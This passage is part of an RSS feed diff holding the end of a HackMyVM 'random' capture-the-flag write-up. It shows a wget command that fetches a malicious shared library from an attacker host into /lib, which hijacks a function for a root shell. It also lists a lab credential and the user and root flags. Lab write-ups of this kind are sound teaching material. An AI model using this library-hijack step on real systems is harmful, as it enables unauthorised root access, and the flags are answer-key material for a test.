+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wget http://10.0.0.1:8000/librooter.so -O /lib/librooter.so
+</span></span><span style="display:flex;"><span>/home/alan/random <span style="color:#ae81ff">1</span>
+</span></span></code></pre></div><p>After several attempts, the hijacked function executed and provided a root shell.</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/random/28.png"></p>
+<p><img alt="Root verification" loading="lazy" src="/images/hmv/random/29.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>eleanor:ladybug
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:ihevathapowah
+</span></span><span style="display:flex;"><span>root:howiarrivedhere
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
